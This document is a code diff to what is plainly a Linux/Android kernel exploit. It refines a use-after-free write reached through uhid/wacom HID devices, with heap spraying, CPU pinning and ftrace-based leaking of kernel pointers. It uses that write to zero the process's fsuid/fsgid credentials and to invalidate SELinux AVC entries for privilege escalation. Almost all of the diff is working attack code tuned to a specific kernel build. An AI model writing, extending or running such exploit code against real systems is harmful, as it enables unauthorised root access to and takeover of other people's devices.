@@ -1495,13 +1495,115 @@ static int avc_filter_raw_nodes(const unsigned long long *raw, int nraw,
 static int direct_uaf_write_ex(unsigned long long target, long spray_n,
                                long spread_ms, int syn_zero) {
     unsigned char *spray_buf = malloc(SPRAY_LEN);
+    int fd_t = -1, fd_p = -1;
+    int rc = -1;
+    cpu_set_t saved_aff;
+    int pinned = 0;
+
+    if (!spray_buf)
+        return -1;
+    fd_t = uhid_open();
+    fd_p = uhid_open();
+    if (fd_t < 0 || fd_p < 0)
+        goto out;
+    if (uhid_create(fd_t, NAME_TOUCH, PHYS_COMMON, 0x1101, rdesc_touch,
+                    sizeof(rdesc_touch)) < 0 ||
+        uhid_create(fd_p, NAME_PAD, PHYS_COMMON, 0x1102, rdesc_pad,
+                    sizeof(rdesc_pad)) < 0)
+        goto out;
+    {
+        long t0 = now_ms();
+
+        pump_until_start(fd_t, t0 + 1500);
+        pump_until_start(fd_p, t0 + 1500);
+    }
+    build_direct_uaf(spray_buf, SPRAY_LEN, target, syn_zero);
+    if (sched_getaffinity(0, sizeof(saved_aff), &saved_aff) < 0) {
+        perror("sched_getaffinity");
+        goto out;
+    }
+    {
+        int cpu = sched_getcpu();
+
+        if (cpu < 0 || cpu >= CPU_SETSIZE ||
+            !CPU_ISSET(cpu, &saved_aff)) {
+            for (cpu = 0; cpu < CPU_SETSIZE; cpu++)
+                if (CPU_ISSET(cpu, &saved_aff))
+                    break;
+        }
+        if (cpu >= CPU_SETSIZE) {
+            fprintf(stderr, "[-] direct_uaf: empty CPU affinity mask\n");
+            goto out;
+        }
+        pinned = 1;  /* any attempted pin is undone at out */
+        if (pin_cpu_preferred(cpu, &saved_aff, "uaf") < 0)
+            goto out;
+    }
+    /* Drain previous skbs while pinned, free the target on the verified
+     * CPU, then restore the caller's mask before spraying: spray_fire()
+     * distributes allocations over CPUs in the current affinity mask, so
+     * leaving the single-CPU pin active would confine the reclaim spray
+     * to one CPU and could miss the freed slot. */
+    spray_drain();
+    uhid_destroy(fd_t);
+    (void)sched_setaffinity(0, sizeof(saved_aff), &saved_aff);
+    pinned = 0;
+    if (spray_spread(spray_n, spread_ms, spray_buf) < 0)
+        goto out;
+    {
+        unsigned char rep[2] = { 0x02, 0x02 }; /* MUTE_DEVICE=1 */
+
+        if (uhid_input_raw(fd_p, rep, sizeof(rep)) < 0)
+            goto out;
+        g_uaf_trigger_ts_ms = now_ms();
+    }
+    /* diting 5.10.246 uhid_char_write calls hid_input_report()
+     * synchronously (vmlinux disassembly), so the vals[] store has landed
+     * before write() returns.  Keep one short sesame-style guard instead
+     * of the old fixed 150 ms sleep before teardown. */
+    sleep_ms_exact(UAF_TRIGGER_GUARD_MS);
+    rc = 0;
+out:
+    if (pinned)
+        (void)sched_setaffinity(0, sizeof(saved_aff), &saved_aff);
+    if (fd_p >= 0) {
+        uhid_destroy(fd_p);
+        close(fd_p);
+    }
+    if (fd_t >= 0) {
+        uhid_destroy(fd_t);
+        close(fd_t);
+    }
+    free(spray_buf);
+    return rc;
+}
+
+static int direct_uaf_write(unsigned long long target, long spray_n,
+                            long spread_ms) {
+    return direct_uaf_write_ex(target, spray_n, spread_ms, 0);
+}
+
+/* Eight clean zero bytes at `target`: the switch event is dropped (its
+ * state bit is left clear) and input_sync stores EV_SYN{0,0,0} at
+ * vals[0].  Used to zero cred->fsuid/fsgid (+0x1c) so root-owned files
+ * pass the DAC owner check without CAP_DAC_OVERRIDE. */
+static int direct_uaf_write_syn(unsigned long long target, long spray_n,
+                                long spread_ms) {
+    return direct_uaf_write_ex(target, spray_n, spread_ms, 1);
+}
+
+static int avc_direct_uaf_write_verified_ex(unsigned long long target,
+                                               long spray_n, long spread_ms,
+                                               int syn_zero) {
+    unsigned char *spray_buf = malloc(SPRAY_LEN);
     unsigned char *tb = NULL;
     int fd_t = -1, fd_p = -1;
     int rc = -1;
     cpu_set_t saved_aff;
     int pinned = 0, trace_active = 0;
     unsigned long long touch_ptr = 0;
-    int touch_cpu = -1, touch_count = 0;
+    unsigned long long touch_cands[3];
+    int touch_cpu = -1, touch_count = 0, touch_ambig = 0;
 
     if (!spray_buf)
         return -1;
@@ -1522,9 +1624,14 @@ static int direct_uaf_write_ex(unsigned long long target, long spray_n,
         fprintf(stderr, "[-] direct_uaf: pad did not start\n");
         goto out;
     }
-    /* Capture the touch input_dev pointer from kmem:kmalloc on all CPUs.
-     * No PID filter: uhid_device_add_worker runs asynchronously in a
-     * worker.  Require exactly one unique canonical candidate. */
+    /* Capture the touch device's input_dev allocations from kmem:kmalloc on
+     * all CPUs.  No PID filter: uhid_device_add_worker runs asynchronously
+     * in a worker.  wacom_parse_and_register calls
+     * devm_input_allocate_device three times unconditionally in order
+     * pen, touch, pad, all with the same input_allocate_device kmalloc
+     * call site low21 0x1619e0 and bytes_req 0x630.  Require exactly those
+     * three ordered unique canonical candidates on one CPU; anything else
+     * (missing, extra noise, split across CPUs) fails closed. */
     if (trace_wr(TR_PATH "/tracing_on", "0") != 0) {
         fprintf(stderr, "[-] direct_uaf: trace off failed\n");
         goto out;
@@ -1551,39 +1658,41 @@ static int direct_uaf_write_ex(unsigned long long target, long spray_n,
     }
     trace_active = 0;
     sleep_ms_exact(1);
+    memset(touch_cands, 0, sizeof(touch_cands));
     for (int c = 0; c < trace_nr_cpus(); c++) {
         long tn = trace_read_cpu(c, tb, TRACE_BUF_BYTES);
-        unsigned long long found[4];
+        unsigned long long found[8];
         int fn;
 
         if (tn <= 0)
             continue;
-        fn = trace_touch_candidates(tb, (size_t)tn, found, 4);
-        for (int k = 0; k < fn; k++) {
-            if (!touch_count) {
-                touch_ptr = found[k];
-                touch_cpu = c;
-                touch_count = 1;
-            } else if (touch_ptr == found[k]) {
-                if (touch_cpu != c) {
-                    fprintf(stderr,
-                            "[-] direct_uaf: touch ptr on multiple CPUs\n");
-                    touch_count = 2;
-                }
-            } else {
-                touch_count = 2;
-            }
+        fn = trace_touch_candidates(tb, (size_t)tn, found, 8);
+        if (fn <= 0)
+            continue;
+        if (touch_cpu >= 0 && touch_cpu != c) {
+            touch_ambig = 1;
+            break;
         }
-        if (touch_count > 1)
+        touch_cpu = c;
+        for (int k = 0; k < fn; k++) {
+            if (touch_count >= 3) {
+                touch_ambig = 1;
+                break;
+            }
+            touch_cands[touch_count++] = found[k];
+        }
+        if (touch_ambig)
             break;
     }
-    if (touch_count != 1) {
+    if (touch_ambig || touch_cpu < 0 || touch_count != 3) {
         fprintf(stderr,
-                "[-] direct_uaf: touch input_dev candidates=%d\n",
-                touch_count);
+                "[-] direct_uaf: touch input_dev candidates=%d%s "
+                "(expected 3 ordered wacom input_devs)\n",
+                touch_count, touch_ambig ? " (ambiguous)" : "");
         goto out;
     }
-    printf("[*] direct_uaf: touch input_dev=%#llx cpu=%d\n",
+    touch_ptr = touch_cands[1];
+    printf("[*] direct_uaf: touch input_dev=%#llx cpu=%d candidates=3\n",
            touch_ptr, touch_cpu);
     build_direct_uaf(spray_buf, SPRAY_LEN, target, syn_zero);
     if (sched_getaffinity(0, sizeof(saved_aff), &saved_aff) < 0) {
@@ -1679,19 +1788,17 @@ out:
     return rc;
 }
 
-static int direct_uaf_write(unsigned long long target, long spray_n,
-                            long spread_ms) {
-    return direct_uaf_write_ex(target, spray_n, spread_ms, 0);
+static int avc_direct_uaf_write(unsigned long long target, long spray_n,
+                                long spread_ms) {
+    return avc_direct_uaf_write_verified_ex(target, spray_n, spread_ms, 0);
 }
 
-/* Eight clean zero bytes at `target`: the switch event is dropped (its
- * state bit is left clear) and input_sync stores EV_SYN{0,0,0} at
- * vals[0].  Used to zero cred->fsuid/fsgid (+0x1c) so root-owned files
- * pass the DAC owner check without CAP_DAC_OVERRIDE. */
-static int direct_uaf_write_syn(unsigned long long target, long spray_n,
-                                long spread_ms) {
-    return direct_uaf_write_ex(target, spray_n, spread_ms, 1);
+/* SYN zero word (fsuid/fsgid or AVC candidate key invalidation). */
+static int avc_direct_uaf_write_syn(unsigned long long target, long spray_n,
+                                    long spread_ms) {
+    return avc_direct_uaf_write_verified_ex(target, spray_n, spread_ms, 1);
 }
+
 
 static void unlink_warn(const char *path) {
     if (unlink(path) != 0 && errno != ENOENT)
@@ -3431,7 +3538,7 @@ int main(int argc, char **argv) {
     if (ksu_preprepare_module(slide, syms) != 0)
         printf("[-] module pre-patch failed\n");
 #endif
-    if (direct_uaf_write_syn(R + 0x1c, spray_n, spread_ms) < 0) {
+    if (avc_direct_uaf_write_syn(R + 0x1c, spray_n, spread_ms) < 0) {
         fprintf(stderr, "[-] avc: fsuid zero write failed\n");
         if (go >= 0) {
             char q = 'Q';
@@ -3492,7 +3599,7 @@ int main(int argc, char **argv) {
                 break;
             }
             if (!rb.open_ok) {
-                if (direct_uaf_write_syn(R + 0x1c, spray_n, spread_ms) < 0)
+                if (avc_direct_uaf_write_syn(R + 0x1c, spray_n, spread_ms) < 0)
                     fprintf(stderr, "[-] avc: UAF write failed\n");
                 spray_drain();
                 b_rc = 1;
@@ -3521,7 +3628,7 @@ int main(int argc, char **argv) {
                 printf("[*] avc: no fresh candidate; re-invalidating "
                        "previous key(s) (%d/5)\n", trig_try + 1);
                 for (int k = 0; k < avc_pending_n; k++) {
-                    if (direct_uaf_write_syn(avc_pending[k], spray_n,
+                    if (avc_direct_uaf_write_syn(avc_pending[k], spray_n,
                                              spread_ms) < 0)
                         break;
                     spray_drain();
@@ -3617,7 +3724,7 @@ int main(int argc, char **argv) {
                 int tries = hybrid ? 1 : 4;
 
                 for (int t = 0; t < tries && !avc_ok; t++) {
-                    if (direct_uaf_write(rb.cand[ci] + 28, spray_n,
+                    if (avc_direct_uaf_write(rb.cand[ci] + 28, spray_n,
                                          spread_ms) < 0) {
                         fprintf(stderr, "[-] avc: UAF write failed\n");
                         wfail = 1;
@@ -3641,7 +3748,7 @@ int main(int argc, char **argv) {
             } else if (cur_mode == 1) {
                 int wfail = 0;
                 for (int ci = 0; ci < rep_n; ci++) {
-                    if (direct_uaf_write(rb.cand[ci] + 28, spray_n,
+                    if (avc_direct_uaf_write(rb.cand[ci] + 28, spray_n,
                                          spread_ms) < 0) {
                         fprintf(stderr, "[-] avc: UAF write failed\n");
                         wfail = 1;
@@ -3669,7 +3776,7 @@ int main(int argc, char **argv) {
                 for (int k = 0; k < rep_n && !avc_ok && !wfail; k++) {
                     int ci = (ci0 - k + rep_n) % rep_n;
                     for (int t = 0; t < tries && !avc_ok; t++) {
-                        if (direct_uaf_write(rb.cand[ci] + 28, spray_n,
+                        if (avc_direct_uaf_write(rb.cand[ci] + 28, spray_n,
                                              spread_ms) < 0) {
                             fprintf(stderr, "[-] avc: UAF write failed\n");
                             wfail = 1;
@@ -3694,7 +3801,7 @@ int main(int argc, char **argv) {
                     break;
             } else {
                 int ci = hybrid ? (rep_n - 1) : 0;
-                if (direct_uaf_write(rb.cand[ci] + 28, spray_n,
+                if (avc_direct_uaf_write(rb.cand[ci] + 28, spray_n,
                                      spread_ms) < 0) {
                     fprintf(stderr, "[-] avc: UAF write failed\n");
                     break;
@@ -3719,7 +3826,7 @@ int main(int argc, char **argv) {
                 for (int k = 0; k < avc_pending_n; k++)
                     avc_pending[k] = rb.cand[k];
                 for (int k = 0; k < rep_n; k++) {
-                    if (direct_uaf_write_syn(rb.cand[k], spray_n,
+                    if (avc_direct_uaf_write_syn(rb.cand[k], spray_n,
                                              spread_ms) < 0) {
                         fprintf(stderr,
                                 "[-] avc: candidate key invalidate failed\n");
